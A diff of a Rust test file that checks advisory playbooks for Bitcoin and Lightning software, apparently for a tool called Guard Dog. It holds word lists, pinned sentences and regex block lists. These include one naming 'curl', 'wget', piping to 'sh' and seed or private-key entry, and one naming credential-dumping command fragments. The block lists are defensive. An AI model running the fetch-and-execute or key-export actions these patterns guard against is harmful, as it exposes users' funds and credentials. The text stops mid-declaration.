@@ -3,6 +3,13 @@
 //! The upgrade targets' release values are checked by `gd-advisories`'s
 //! `starter_feed_targets` test with its range evaluator; this file checks the
 //! documents' shape, coverage, sources, ratings, questions and step safety.
+//!
+//! Step safety has two lines. The first is `REVIEWED_TEXT`: the sha256 of
+//! every operator-facing text, so any change to a word fails until the table
+//! is updated in the same commit, where a reviewer sees both. The second is
+//! the word lists, the pinned sentences and the clause openers, which catch a
+//! step about money, seeds, passphrases or credentials even when the table
+//! was updated without a careful read.
 #![cfg(test)]
 
 use std::collections::{BTreeMap, BTreeSet};
@@ -27,6 +34,58 @@ const DNS: &str = "x_lightning-labs-2026-lnd-dns-bootstrap-type-assertion-panic"
 const GOSSIP: &str = "x_lightning-labs-2026-lnd-gossip-validation-barrier-stall";
 const TAPD: &str = "x_lightning-labs-2026-lnd-tapd-cancelled-htlc-marked-settled";
 
+// Money, seeds, passphrases, invoices and credentials.
+
+/// The one sentence a playbook gives about funds, seeds, passphrases,
+/// invoices or credentials. Guard Dog gives no steps for them: no stopping
+/// point, no timing and no procedure. Each detail of such a step that is wrong
+/// or missing loses money, and the vendor's own advisory is the one its makers
+/// keep current.
+const VENDOR_FORM: &str = "This advisory involves your {thing}: read {vendor}'s own advisory and follow its instructions; Guard Dog does not give steps for moving funds or handling seeds, passphrases or credentials.";
+/// What a money advisory may say it involves.
+const THINGS: &[&str] = &["funds", "seed", "credentials", "funds and credentials"];
+/// Every advisory whose remedy involves funds, seeds, passphrases, invoices or
+/// credentials, with what it involves and whose advisory to read. Each of its
+/// playbooks, in the feed and in the corpus, says only what is affected, how
+/// to check the version and the upgrade target, plus its vendor sentence
+/// once, before the upgrade.
+const MONEY_CLASS: &[(&str, &str, &str)] = &[
+    (COLDCARD, "seed", "Coinkite"),
+    (BTCPAY_MACAROONS, "funds and credentials", "BTCPay Server"),
+    (ALBY_HUB, "funds and credentials", "Alby"),
+    (RTL, "funds", "Ride The Lightning"),
+    (TAPD, "funds", "Lightning Labs"),
+];
+/// What each playbook of a money advisory states once, in the feed and in the
+/// corpus: what upgrading does not fix, and which seeds count as affected. An
+/// upgrade is then never read as the whole remedy.
+const REQUIRED_FACTS: &[(&str, &str)] = &[
+    (COLDCARD, COLDCARD_UPDATING),
+    (COLDCARD, COLDCARD_UNKNOWN),
+    (COLDCARD, COLDCARD_DERIVED),
+    (BTCPAY_MACAROONS, BTCPAY_STOLEN),
+    (ALBY_HUB, ALBY_TAKEN_OVER),
+    (TAPD, TAPD_SETTLED),
+];
+/// The only instructions a money advisory's playbook gives: check, update or
+/// upgrade, and treat a seed of unknown origin as affected.
+const MONEY_INSTRUCTIONS: &[&str] = &["check", "update", "upgrade", "treat"];
+/// Every word a clause of a money advisory's playbook opens with, outside its
+/// vendor sentence (see `clause_openers`). None is an instruction beyond
+/// `MONEY_INSTRUCTIONS`, and the list must match the playbooks exactly.
+const MONEY_OPENERS: &str = "a alby an any at both btcpay check connected does edge firmware forwarded if including is later lightning lnd mk3 mk5 neither newer no not older private ride rtl standard such tapd the track treat tunnel unique update updating upgrade upgrading what whether which with";
+/// Instruction verbs: `MONEY_OPENERS` holds none beyond `MONEY_INSTRUCTIONS`.
+const INSTRUCTION_VERBS: &str = r"(?i)^(take|taking|keep|keeping|close|closing|open|opening|stop|stopping|start|starting|limit|limiting|publish|publishing|connect|reconnect|disconnect|contact|confirm|confirming|review|reviewing|run|running|use|using|set|coordinate|go|look|watch|plan|install|installing|restart|reboot|reindex|turn|share|sharing|give|giving|enable|disable|follow|following|read|ask|call|email|visit|download|log|scan|wait|hold|holding|avoid|isolate|shut|unplug|switch|put|store|record|note|test|try|rebuild|reinstall|rescan|resync|protect|bookmark|make|remove|rely|release|fulfil|fulfill|ship|deliver|refund|return)$";
+/// A stopping point or timing. A money advisory's playbook, questions and
+/// inclusion reason use none of these outside its vendor sentence.
+const STOP_OR_TIMING: &str = r"(?i)\b(do not|don't|never|until|till|once|then|now|immediately|right away|meantime|meanwhile|wait|waiting|first|before you|after you|before upgrading|after upgrading|before updating|after updating)\b";
+/// The words a money advisory's owner question may start with: each asks for a
+/// fact the matcher needs, never for an action.
+const QUESTION_WORDS: &[&str] = &[
+    "Is", "Are", "Does", "Do", "Did", "Can", "Could", "Which", "What", "Who", "How", "Was", "Were",
+    "Has", "Have",
+];
+
 /// Phrases no step or question may contain.
 const REFUSED_PHRASES: &str = r"(?i)paste|type your seed|enter your seed|mnemonic into|private key|send (your )?(funds|bitcoin|sats) to|curl |wget |\| *sh\b|bash <\(|password into|macaroon into|rune into";
 
@@ -36,7 +95,10 @@ const REFUSED_PHRASES: &str = r"(?i)paste|type your seed|enter your seed|mnemoni
 const SECRET_TERMS: &[(&str, &str)] = &[
     ("seed", r"(?i)\bseed"),
     ("mnemonic", r"(?i)\bmnemonic"),
-    ("recovery phrase", r"(?i)\brecovery (phrase|words)\b"),
+    (
+        "recovery phrase",
+        r"(?i)\brecovery (phrases?|words|terms|kits?|sheets?|cards?)\b",
+    ),
     ("passphrase", r"(?i)\bpassphrase"),
     ("password", r"(?i)\bpassword"),
     ("private key", r"(?i)\bprivate keys?\b"),
@@ -54,29 +116,41 @@ const SECRET_TERMS: &[(&str, &str)] = &[
         "app connection",
         r"(?i)\bapp connections?\b|\bnwc\b|\bnostr wallet connect\b",
     ),
-    ("connection string", r"(?i)\bconnection strings?\b"),
+    (
+        "connection string",
+        r"(?i)\bconnection (strings?|details|uris?|urls?|codes?|files?)\b|\blndconnect",
+    ),
+    (
+        "access code",
+        r"(?i)\b(unlock|login|access|recovery|backup|auth|authentication|verification|pairing|one-time|2fa|totp) codes?\b|\bqr codes?\b",
+    ),
+    (
+        "access file",
+        r"(?i)\b(admin|access|auth|login) files?\b|\bprivate (config|configuration|settings)\b",
+    ),
 ];
 
-/// Every reviewed place a step or question names a secret. The list must match
-/// the feed exactly, so it can neither grow quietly nor go stale.
+/// Every reviewed place a step or question names a secret, outside the
+/// vendor sentence. The list must match the feed and the corpus exactly, so it
+/// can neither grow quietly nor go stale.
 const SECRETS_NAMED: &[(&str, &str)] = &[
-    // Where the seed came from, its backups and its replacement, and the
-    // passphrase that lowers the risk but does not repair it.
+    // Which seeds are affected, and the passphrase that does not repair one.
     (COLDCARD, "seed"),
     (COLDCARD, "passphrase"),
-    // The macaroons BTCPay Server may have leaked, and the credential theft
-    // risk an install with no LND does not have.
+    // A macaroon already stolen keeps working after the upgrade.
     (BTCPAY_MACAROONS, "macaroon"),
-    (BTCPAY_MACAROONS, "credential"),
-    // The unlock password, and the app connections a takeover leaves behind.
+    // A takeover's app connections keep spending without the unlock password.
     (ALBY_HUB, "password"),
     (ALBY_HUB, "app connection"),
     // NUT-14 hash-locked tokens are the feature the advisory concerns.
     (CASHU, "token"),
 ];
+/// Secret words that name a feature, not a credential. Every other advisory in
+/// `SECRETS_NAMED` must be a money advisory.
+const FEATURE_SECRETS: &[(&str, &str)] = &[(CASHU, "token")];
 
-/// Words for money, what holds or carries it, and who keeps it.
-const FUND_WORDS: &str = r"(?i)\b(funds?|money|cash|fiat|bitcoins?|btc|sats?|satoshis?|coins?|stacks?|balances?|wallets?|invoices?|payments?|transactions?|utxos?|psbts?|ecash|liquidity|channels?|custody|custodial|custodians?)\b";
+/// Words for money, what holds or carries it, where it goes, and who keeps it.
+const FUND_WORDS: &str = r"(?i)\b(funds?|money|cash|fiat|bitcoins?|btc|sats?|satoshis?|coins?|stacks?|balances?|wallets?|invoices?|payments?|transactions?|utxos?|psbts?|ecash|liquidity|channels?|custody|custodial|custodians?|fees?|address(es)?|payouts?|destinations?|derivations?|descriptors?)\b";
 /// Words for moving, paying, receiving or signing for money, in every form.
 const FUND_VERBS: &str = r"(?i)\b(moves?|moved|moving|sends?|sending|sent|sweeps?|sweeping|swept|transfers?|transferred|transferring|withdraws?|withdrawing|withdrawn|withdrew|spends?|spending|spent|pays?|paying|paid|settles?|settled|settling|deposits?|deposited|depositing|refunds?|refunded|refunding|donates?|donated|donating|tips?|tipped|tipping|zaps?|zapped|zapping|receives?|received|receiving|signs?|signed|signing|broadcasts?|broadcasting|consolidates?|consolidated|consolidating|swaps?|swapped|swapping|lends?|lent|lending|leases?|leased|leasing|buys?|bought|buying|sells?|sold|selling|fund|funded|funding)\b";
 /// Words for rotating or reissuing a credential.
@@ -84,6 +158,11 @@ const ROTATION_WORDS: &str = r"(?i)\b(rotat(e|es|ed|ing|ion|ions)|revok(e|es|ed|
 /// Words for a seed's backup and the randomness it was made from.
 const SEED_WORDS: &str =
     r"(?i)\b(words?|backups?|dice|entropy|randomness|fingerprints?|bip-?[0-9]+|duress)\b";
+/// Pieces of a word for money, moving it or a credential, matched anywhere in
+/// a word, so command names that glue them to other words ("sendcoins",
+/// "dumpprivkey", "createrune", "changepassword") count too.
+const GLUED: &str =
+    r"(?i)(send|pay|sweep|coin|channel|wallet|macaroon|password|rune|bake|priv|dump)";
 /// Names that contain one of those words but name no money or secret. Each is
 /// read as the plain words beside it before a sentence is checked.
 const PROPER_NAMES: &[(&str, &str)] = &[
@@ -91,433 +170,259 @@ const PROPER_NAMES: &[(&str, &str)] = &[
     ("Bitcoin network", "the chain"),
     ("Delving Bitcoin", "the forum"),
     ("DNS seed", "DNS server"),
-    ("bitcoin-cli", "the command line tool"),
+    ("BTCPay Server", "the store server"),
+    ("BTCPay", "the store server"),
+    ("Coinkite", "the hardware maker"),
 ];
 /// Clause openers that would turn a kept sentence into a procedure for moving
 /// funds, handling a seed or rotating a credential.
 const PROCEDURE: &str = r"(?i)^(moves?|moving|sends?|sending|sweeps?|sweeping|transfers?|transferring|withdraws?|withdrawing|spends?|spending|pays?|paying|settles?|settling|deposits?|depositing|refunds?|refunding|donates?|donating|tips?|tipping|zaps?|zapping|receives?|receiving|signs?|signing|broadcasts?|broadcasting|consolidates?|consolidating|swaps?|swapping|lends?|lending|leases?|leasing|buys?|buying|sells?|selling|fund|funding|rotat(e|es|ed|ing)|revok(e|es|ed|ing)|regenerat(e|es|ed|ing)|bak(e|es|ed|ing)|rekey|reissue|makes?|making|creates?|creating|generates?|generating|derives?|deriving|restores?|restoring|recovers?|recovering|imports?|importing|exports?|exporting|writes?|writing|copy|copies|copying|types?|typing|enters?|entering|verify|verifies|verifying|reads?|reading|back|clears?|clearing|wipes?|wiping|erases?|erasing|destroys?|destroying|resets?|resetting|deletes?|deleting|removes?|removing|replaces?|replacing|changes?|changing|sets?|setting|adds?|adding)$";
+/// Words that make a kept sentence tell the reader what to do: a kept sentence
+/// states a fact, a check or a question, never advice.
+const KEPT_ADVICE: &str = r"(?i)\b(you can|you could|you may|you might|you should|you must|you need to|please|be sure to|make sure|remember to|do not|don't)\b";
 
 /// What the safety judge says about a sentence that names funds, a seed, a
 /// passphrase or a credential, or uses a word for moving funds or rotating a
 /// credential, and is not one of its advisory's pinned sentences.
 const NOT_PINNED: &str =
     "names funds, a seed, a passphrase or a credential outside this advisory's pinned sentences";
+/// What the judge says about a stopping point or timing in a money advisory.
+const STOP_OR_TIMING_LABEL: &str =
+    "a stopping point or timing; a money advisory leaves both to the vendor's own advisory";
+/// What the judge says about an instruction a money advisory may not give.
+const MONEY_OPENER_LABEL: &str =
+    "a clause opens with a word money advisories' reviewed steps never open one with";
 
-/// (a) The risk and the safe stopping point, in one sentence.
-const STOP_FORM: &str = "Do not {act} until {done}.";
-/// (b) The vendor's own procedure, by name and with no link. Guard Dog never
-/// spells out how to move funds, make, derive or restore a seed, handle a
-/// passphrase, or rotate a key, macaroon, rune or app connection.
-const FOLLOW_FORM: &str = "Follow {vendor}'s own instructions to {procedure}.";
-const FOLLOWING_FORM: &str = "{Procedure}, following {vendor}'s own instructions.";
-const IF_FOLLOWING_FORM: &str = "{Condition}, {procedure}, following {vendor}'s own instructions.";
-const ROTATE_FORM: &str = "Rotate every {product} {credential} now, before reconnecting anything, with your platform's or {product}'s own rotation procedure for its database backend; until then, treat any stolen {credential} as working.";
-const VENDOR_FORMS: &[&str] = &[FOLLOW_FORM, FOLLOWING_FORM, IF_FOLLOWING_FORM, ROTATE_FORM];
-/// The reviewed values for each slot of the forms. Every value must be used,
-/// so the list cannot go stale. A procedure is a short phrase that names the
-/// procedure and never spells out its steps.
-const FILL_INS: &[(&str, &[&str])] = &[
-    ("vendor", &["Coinkite", "Alby"]),
-    ("product", &["LND"]),
-    ("credential", &["macaroon"]),
-    (
-        "procedure",
-        &[
-            "move to a new seed",
-            "revoke every app connection (NWC) in Alby Hub",
-            "change its unlock password after upgrading",
-        ],
-    ),
-    ("condition", &["If the Hub was taken over"]),
-    (
-        "act",
-        &[
-            "change anything on the device",
-            "move funds or clear any seed",
-            "clear the old seed or destroy its backup",
-            "treat the move as finished",
-        ],
-    ),
-    (
-        "done",
-        &[
-            "you have checked the old seed's backup, passphrase included, with Coinkite's own instructions",
-            "a new seed, made from fresh randomness on a hardware wallet with unaffected firmware and never derived from the old one, has a backup you have checked, passphrase included",
-            "the funds are confirmed in the new wallet",
-            "no BTCPay Server store, exchange, mining pool or anything else can still pay to the old wallet",
-        ],
-    ),
-];
-
-/// One reviewed sentence that may name funds, a seed, a passphrase or a
-/// credential, or use a word for moving funds or rotating a credential.
-#[derive(Clone, Copy, Debug)]
-enum Pinned<'a> {
-    /// (a) `STOP_FORM` or (b) one of `VENDOR_FORMS`, with one reviewed fill-in
-    /// per slot, in the order the form first names its slots.
-    Form(&'a str, &'a [&'a str]),
-    /// (c) A fact, check or owner question kept word for word: what is
-    /// affected, that no funds are at risk, what to look for after a theft. It
-    /// may name money or a secret, but no clause of it opens with a word from
-    /// `PROCEDURE`, so it cannot carry a procedure.
-    Kept(&'a str),
-}
-
-/// Every pinned sentence, by advisory. A sentence an operator reads (a feed
-/// step, question or note, or a step of the corpus record's own playbook,
-/// which `gd-scan` shows in its report) that names funds, a seed, a passphrase
-/// or a credential, or uses a word for moving funds or rotating a credential,
-/// must be one of its advisory's. The list must match the feed and the corpus
-/// exactly.
-const PINNED: &[(&str, Pinned)] = &[
-    // What is affected: the seed's origin decides, a derived seed is affected
-    // too, and a passphrase or the dice change the risk as the record says.
-    (
-        COLDCARD,
-        Pinned::Kept(
-            "Updating the firmware alone does not repair a seed generated on affected firmware: what matters is the device and firmware that generated the seed, not the device you sign with today.",
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept(
-            "If you cannot tell which device or firmware generated the seed, treat the seed as affected.",
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept(
-            "A seed built with at least 50 independent, private dice rolls is not at risk from this flaw alone.",
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept("A strong, unique passphrase lowers the risk but does not repair the seed."),
-    ),
-    (COLDCARD, Pinned::Kept(COLDCARD_DERIVED)),
-    (
-        COLDCARD,
-        Pinned::Kept("An affected seed has to be replaced."),
-    ),
-    // The stopping points, and Coinkite's own procedure by name.
-    (
-        COLDCARD,
-        Pinned::Form(
-            STOP_FORM,
-            &[
-                "change anything on the device",
-                "you have checked the old seed's backup, passphrase included, with Coinkite's own instructions",
-            ],
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Form(
-            STOP_FORM,
-            &[
-                "move funds or clear any seed",
-                "a new seed, made from fresh randomness on a hardware wallet with unaffected firmware and never derived from the old one, has a backup you have checked, passphrase included",
-            ],
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Form(FOLLOW_FORM, &["Coinkite", "move to a new seed"]),
-    ),
-    (
-        COLDCARD,
-        Pinned::Form(
-            STOP_FORM,
-            &[
-                "clear the old seed or destroy its backup",
-                "the funds are confirmed in the new wallet",
-            ],
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Form(
-            STOP_FORM,
-            &[
-                "treat the move as finished",
-                "no BTCPay Server store, exchange, mining pool or anything else can still pay to the old wallet",
-            ],
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept("Which device generated your wallet seed, and when?"),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept(
-            "Which firmware version and release track did that device run when it generated the seed?",
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept(
-            "Did you use at least 50 independent, private dice rolls when creating the seed?",
-        ),
-    ),
-    (
-        COLDCARD,
-        Pinned::Kept(
-            "Coinkite reports theft from wallets whose seeds were made with weak randomness, and those seeds stay at risk after a firmware update.",
-        ),
-    ),
-    // LND's own rotation for its database backend, the theft check and the
-    // install with no LND.
-    (
-        BTCPAY_MACAROONS,
-        Pinned::Form(ROTATE_FORM, &["LND", "macaroon"]),
-    ),
-    (
-        BTCPAY_MACAROONS,
-        Pinned::Kept(
-            "If an LND node was set up with BTCPay Server or connected to it while it ran an affected version, check the node for payments you did not make, unexpected channel closes and unfamiliar peers.",
-        ),
-    ),
-    (BTCPAY_MACAROONS, Pinned::Kept(BTCPAY_NO_LND)),
-    (
-        BTCPAY_MACAROONS,
-        Pinned::Kept(
-            "Stolen LND macaroons can give full control of the node, including its funds, and the project confirmed that attackers used this and users lost funds.",
-        ),
-    ),
-    // A takeover leaves app connections that keep spending; Alby's own
-    // procedures revoke them and change the unlock password.
-    (ALBY_HUB, Pinned::Kept(ALBY_TAKEOVER)),
-    (
-        ALBY_HUB,
-        Pinned::Form(
-            FOLLOWING_FORM,
-            &["revoke every app connection (NWC) in Alby Hub", "Alby"],
-        ),
-    ),
-    (
-        ALBY_HUB,
-        Pinned::Form(
-            IF_FOLLOWING_FORM,
-            &[
-                "If the Hub was taken over",
-                "change its unlock password after upgrading",
-                "Alby",
-            ],
-        ),
-    ),
-    (
-        ALBY_HUB,
-        Pinned::Kept(
-            "If the Hub was taken over, contact Alby's security team and check the wallet for payments you did not make.",
-        ),
-    ),
-    (
-        ALBY_HUB,
-        Pinned::Kept(
-            "The cited report describes wallet takeover with the ability to spend its funds when the management interface is exposed.",
-        ),
-    ),
-    (
-        ALBY_HUB,
-        Pinned::Kept(
-            "No vendor advisory or rating could be retrieved, so Guard Dog rates it from the reported impact: an attacker spending the wallet's funds.",
-        ),
-    ),
-    // Elsewhere: no funds at risk, theft checks, payment state and ratings.
-    ("CVE-2024-35202", Pinned::Kept("No funds are involved.")),
-    (
-        LND_ONION,
-        Pinned::Kept(
-            "If the upgrade must wait, use the CVE record's stopgaps: run LND with --rejecthtlc and turn off forwarding on your channels, or run it with --nolisten.",
-        ),
-    ),
-    (
-        LND_ONION,
-        Pinned::Kept(
-            "The reviewed record carries no vendor rating, so Guard Dog rates it from the impact: anyone who can send the node a payment can crash it.",
-        ),
-    ),
-    (
-        "CVE-2025-46598",
-        Pinned::Kept("No funds are at risk: this is a slowdown, not a theft route."),
-    ),
-    (
-        "CVE-2025-62859",
-        Pinned::Kept("No funds are at risk: this only delays new blocks."),
-    ),
-    ("CVE-2026-117349", Pinned::Kept("No funds are at risk.")),
-    (
-        RTL,
-        Pinned::Kept(
-            "Upgrade Ride The Lightning to 0.15.12 or newer, then check the node for rebalance payments you did not start.",
-        ),
-    ),
-    (
-        RTL,
-        Pinned::Kept(
-            "The vendor rates this Medium because forced rebalances can incur routing fees and shift channel balances.",
-        ),
-    ),
-    (
-        CASHU,
-        Pinned::Kept("Does the mint accept NUT-14 hash-locked tokens?"),
-    ),
-    (
-        FEDIMINT,
-        Pinned::Kept(
-            "The release notes describe a way a gateway could have lost funds, and requests that could take guardians and gateways offline.",
-        ),
-    ),
-    (
-        BRONTIDE,
-        Pinned::Kept(
-            "Guard Dog rates it medium because any connected peer, with no channel needed, can keep taking a payment node offline.",
-        ),
-    ),
-    (GOSSIP, Pinned::Kept("No action on funds is needed.")),
-    (
-        TAPD,
-        Pinned::Kept(
-            "If you rely on the tapd invoice interceptor or any other HtlcModifier client, do not release goods or credit on invoice state alone until you have upgraded: confirm the payment arrived in your balance.",
-        ),
-    ),
-    (
-        TAPD,
-        Pinned::Kept(
-            "Do you use the tapd invoice interceptor or any other HtlcModifier client, and if applicable which tapd or Lightning Terminal version is running?",
-        ),
-    ),
-    (
-        TAPD,
-        Pinned::Kept("Do you release goods or credit based on the LND invoice state?"),
-    ),
-    (
-        TAPD,
-        Pinned::Kept(
-            "Lightning Labs rates this T1: a cancelled payment can look settled, so a merchant could release goods or credit for money that never arrived.",
-        ),
-    ),
-    // The corpus records' own playbooks, where their words differ from the
-    // feed's: no funds at risk, theft checks and payment state.
+/// Facts, checks and owner questions that name funds, a seed, a passphrase or
+/// a credential, or use a word for moving funds or rotating a credential, kept
+/// word for word, by advisory. A sentence an operator reads that does so (a
+/// feed step, question or note, an inclusion reason, or a step or the summary
+/// of a corpus record, which `gd-scan` shows) must be one of its advisory's
+/// kept sentences or its vendor sentence. A kept sentence states a fact, a
+/// check or a question: no clause of it opens with a verb from `PROCEDURE`,
+/// and it never says "you can", "please" or "do not". The list must match the
+/// documents exactly, so it can neither grow quietly nor go stale.
+const KEPT: &[(&str, &str)] = &[
+    // No funds are at risk.
+    ("CVE-2024-35202", "No funds are involved."),
     (
         "CVE-2024-35202",
-        Pinned::Kept("A crash is recoverable by restarting the node; no funds are involved."),
+        "A crash is recoverable by restarting the node; no funds are involved.",
+    ),
+    // The CVE record's stopgaps (forwarding on channels), the payments that
+    // carry the attack, and why it is included.
+    (
+        LND_ONION,
+        "If the upgrade must wait, use the CVE record's stopgaps: run LND with --rejecthtlc and turn off forwarding on your channels, or run it with --nolisten.",
     ),
     (
         LND_ONION,
-        Pinned::Kept(
-            "If you cannot update right away, the CVE record's stopgaps are --rejecthtlc together with turning off forwarding on your channels, or --nolisten.",
-        ),
+        "If you cannot update right away, the CVE record's stopgaps are --rejecthtlc together with turning off forwarding on your channels, or --nolisten.",
+    ),
+    (
+        LND_ONION,
+        "A remote sender can exhaust memory and take LND offline.",
+    ),
+    (
+        LND_ONION,
+        "The reviewed record carries no vendor rating, so Guard Dog rates it from the impact: anyone who can send the node a payment can crash it.",
+    ),
+    (
+        LND_ONION,
+        "LND operators need an update path for remote payment traffic that can take their node offline.",
+    ),
+    // The dashboard's web address, not a payment address.
+    (
+        "CVE-2024-49379",
+        "Until you have upgraded, open the Umbrel dashboard only from your bookmark or by typing its usual address yourself, never from a link someone gave you.",
+    ),
+    // Inclusion reasons whose verbs only look like money words.
+    (
+        "CVE-2024-52911",
+        "Bitcoin Core upgrades address a block-validation crash that can affect nodes outside mining setups.",
+    ),
+    (
+        "CVE-2024-52922",
+        "Bitcoin Core operators can avoid block download delays by moving off affected releases.",
     ),
     (
         "CVE-2025-46598",
-        Pinned::Kept("No funds are at risk; this is a slowdown, not a theft route."),
+        "No funds are at risk: this is a slowdown, not a theft route.",
+    ),
+    (
+        "CVE-2025-46598",
+        "No funds are at risk; this is a slowdown, not a theft route.",
+    ),
+    (
+        "CVE-2025-46598",
+        "Bitcoin Core: specially crafted unconfirmed transactions can waste a node's CPU and delay block propagation",
     ),
     (
         "CVE-2025-62859",
-        Pinned::Kept(
-            "No fund loss is involved: it only delays new blocks, so there is no need to move anything.",
-        ),
+        "No funds are at risk: this only delays new blocks.",
     ),
     (
-        "CVE-2026-117346",
-        Pinned::Kept(
-            "On a 32-bit system or with blocks on FAT32, updating does not remove the risk; plan to move the node to a 64-bit system and a modern file system.",
-        ),
+        "CVE-2025-62859",
+        "No funds are at risk: it only delays new blocks.",
     ),
+    // The command line tool's name holds "bitcoin".
+    (
+        "CVE-2025-62859",
+        "Check the Bitcoin Core version (bitcoin-cli -version or the node's About screen).",
+    ),
+    (
+        "CVE-2025-62859",
+        "Bitcoin Core: a peer sending a compact block with tampered witness data can stall block processing",
+    ),
+    ("CVE-2026-117349", "No funds are at risk."),
     (
         "CVE-2026-117349",
-        Pinned::Kept(
-            "Until then, watch the node's memory use and restart it if it keeps climbing; no funds are at risk.",
-        ),
+        "Until then, watch the node's memory use and restart it if it keeps climbing; no funds are at risk.",
+    ),
+    // A stolen macaroon keeps working after the upgrade, and what it controls.
+    (BTCPAY_MACAROONS, BTCPAY_STOLEN),
+    (
+        BTCPAY_MACAROONS,
+        "Stolen LND macaroons can give full control of the node, including its funds, and the project confirmed that attackers used this and users lost funds.",
+    ),
+    (
+        BTCPAY_MACAROONS,
+        "BTCPay deployments that use LND can have the node's macaroons stolen, and those give control of the node and its funds.",
+    ),
+    (
+        BTCPAY_MACAROONS,
+        "BTCPay Server before 2.4.2: anyone on the internet can download LND macaroon credential files",
+    ),
+    // Forced rebalances cost fees and shift channel balances.
+    (
+        RTL,
+        "The vendor rates this Medium because forced rebalances can incur routing fees and shift channel balances.",
     ),
     (
         RTL,
-        Pinned::Kept(
-            "Until then, keep RTL off the public internet and check the node for rebalance payments you did not start.",
-        ),
+        "Ride The Lightning operators using Eclair can lose routing fees and have channel balances shifted by an outsider.",
     ),
     (
+        RTL,
+        "RTL up to 0.15.11: one Eclair route lacks login protection and lets an outside caller force circular rebalance payments",
+    ),
+    // NUT-14 hash-locked tokens are the feature the advisory concerns.
+    (CASHU, "Does the mint accept NUT-14 hash-locked tokens?"),
+    (
+        CASHU,
+        "Cashu Nutshell before 0.18.0: a mint does not limit the size of a spent token's preimage and can be filled with data",
+    ),
+    // A takeover's app connections keep spending, and the reported impact.
+    (ALBY_HUB, ALBY_TAKEN_OVER),
+    (
+        ALBY_HUB,
+        "The cited report describes wallet takeover with the ability to spend its funds when the management interface is exposed.",
+    ),
+    (
+        ALBY_HUB,
+        "No vendor advisory or rating could be retrieved, so Guard Dog rates it from the reported impact: an attacker spending the wallet's funds.",
+    ),
+    (
+        ALBY_HUB,
+        "Self-hosted Alby Hub operators whose management interface can be reached from the internet can lose the wallet's funds to a takeover.",
+    ),
+    // Which seeds are affected: the seed's origin decides, a derived seed is
+    // affected too, and a passphrase or the dice change the risk as the record
+    // says. The questions ask where the seed came from.
+    (COLDCARD, COLDCARD_UPDATING),
+    (COLDCARD, COLDCARD_UNKNOWN),
+    (
+        COLDCARD,
+        "A seed built with at least 50 independent, private dice rolls is not at risk from this flaw alone.",
+    ),
+    (
+        COLDCARD,
+        "A strong, unique passphrase lowers the risk but does not repair the seed.",
+    ),
+    (COLDCARD, COLDCARD_DERIVED),
+    (
+        COLDCARD,
+        "Which device generated your wallet seed, and when?",
+    ),
+    (
+        COLDCARD,
+        "Which firmware version and release track did that device run when it generated the seed?",
+    ),
+    (
+        COLDCARD,
+        "Did you use at least 50 independent, private dice rolls when creating the seed?",
+    ),
+    (
+        COLDCARD,
+        "Coinkite reports theft from wallets whose seeds were made with weak randomness, and those seeds stay at risk after a firmware update.",
+    ),
+    (
+        COLDCARD,
+        "Coldcard owners who use the device to secure node-related funds may hold a seed created on affected firmware, which a firmware update does not repair.",
+    ),
+    (
+        COLDCARD,
+        "Coldcard: firmware released from 2021 to July 2026 generated seeds with weak randomness; updating does not fix existing seeds",
+    ),
+    // Ratings: what a gateway could have lost, and a payment node offline.
+    (
         FEDIMINT,
-        Pinned::Kept(
-            "Go straight to 0.11.2 or later, not through 0.11.0 or 0.11.1, as the 0.12.0 release notes warn; older lines should move to a supported release.",
-        ),
+        "The release notes describe a way a gateway could have lost funds, and requests that could take guardians and gateways offline.",
     ),
     (
         BRONTIDE,
-        Pinned::Kept(
-            "If LND keeps getting killed for running out of memory, look in the logs for a peer sending heavy traffic and disconnect it (lncli disconnect).",
-        ),
+        "Guard Dog rates it medium because any connected peer, with no channel needed, can keep taking a payment node offline.",
+    ),
+    (
+        BRONTIDE,
+        "LND: a peer sending heavy message traffic can exhaust the node's memory",
+    ),
+    (GOSSIP, "No action on funds is needed."),
+    (
+        GOSSIP,
+        "If gossip seems stuck in the meantime, restart LND; no action on funds is needed.",
     ),
     (
         GOSSIP,
-        Pinned::Kept(
-            "If gossip seems stuck in the meantime, restart LND; no action on funds is needed.",
-        ),
+        "LND: a flood of malformed channel announcements can stall the node's gossip processing",
+    ),
+    // A cancelled payment marked settled, and the invoice interceptor.
+    (TAPD, TAPD_SETTLED),
+    (
+        TAPD,
+        "Do you use the tapd invoice interceptor or any other HtlcModifier client, and if applicable which tapd or Lightning Terminal version is running?",
     ),
     (
         TAPD,
-        Pinned::Kept(
-            "Check whether you run Lightning Terminal or tapd with the invoice interceptor, or any program that uses lnd's HtlcModifier RPC, and the lnd and tapd versions.",
-        ),
+        "Do you release goods or credit based on the LND invoice state?",
     ),
     (
         TAPD,
-        Pinned::Kept(
-            "Until then, do not release goods or credit based only on invoice state; confirm the payment arrived in your balance.",
-        ),
+        "Lightning Labs rates this T1: a cancelled payment can look settled, so a merchant could release goods or credit for money that never arrived.",
+    ),
+    (
+        TAPD,
+        "Operators using LND invoice interceptors can see a cancelled payment marked settled and release goods or credit for a payment that did not arrive.",
+    ),
+    (
+        TAPD,
+        "Check whether you run Lightning Terminal or tapd with the invoice interceptor, or any program that uses lnd's HtlcModifier RPC, and the lnd and tapd versions.",
+    ),
+    (
+        TAPD,
+        "LND with Taproot Assets: an invoice can show as paid after its payment was actually sent back",
     ),
 ];
 
-/// Pinned sentences the tests look for by name.
-const COLDCARD_OLD_BACKUP_STOP: &str = "Do not change anything on the device until you have checked the old seed's backup, passphrase included, with Coinkite's own instructions.";
-const COLDCARD_NEW_SEED_STOP: &str = "Do not move funds or clear any seed until a new seed, made from fresh randomness on a hardware wallet with unaffected firmware and never derived from the old one, has a backup you have checked, passphrase included.";
-const COLDCARD_KEEP_OLD_STOP: &str = "Do not clear the old seed or destroy its backup until the funds are confirmed in the new wallet.";
-const COLDCARD_RECEIVING_STOP: &str = "Do not treat the move as finished until no BTCPay Server store, exchange, mining pool or anything else can still pay to the old wallet.";
+/// Kept sentences the tests and `REQUIRED_FACTS` name.
+const COLDCARD_UPDATING: &str = "Updating the firmware alone does not repair a seed generated on affected firmware: what matters is the device and firmware that generated the seed, not the device you use today.";
+const COLDCARD_UNKNOWN: &str =
